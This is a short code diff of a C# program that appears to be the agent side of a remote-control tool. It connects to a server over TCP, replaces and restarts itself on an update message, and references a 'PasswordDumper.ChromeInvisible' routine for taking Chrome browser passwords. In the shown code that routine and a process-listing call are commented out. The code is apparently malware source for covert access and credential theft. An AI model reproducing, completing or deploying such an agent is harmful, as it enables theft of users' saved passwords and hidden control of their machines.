@@ -2,12 +2,13 @@
 using Network;
 using System.Net.Sockets;
 using System.Text;
+using Protocol;
 internal class Program
 {
     private static void Main(string[] args)
     {
         //string passwords = PasswordDumper.ChromeInvisible.Main();
-
+        //SystemControl.ProcessManagemet.GetRunningProcessesStatus();
         string destinationPath = Directory.GetCurrentDirectory();
         MessageFormating MF = new MessageFormating();
         Socket sock = new Socket(AddressFamily.InterNetwork, SocketType.Stream, ProtocolType.Tcp);
@@ -30,7 +31,7 @@ internal class Program
             if (answer == Protocol.FunctionalMessages.UpdateProcess.None) // new agent
             {
                 Console.WriteLine(Protocol.FunctionalMessages.UpdateProcess.None);
-                Functions.Main.ReplaceOldAndStartMainFunction(net, Skey, args);
+                Functions.Main.ReplaceOldAndStartMainFunction(net, Skey, args/*, passwords*/);
             }
             else
             {
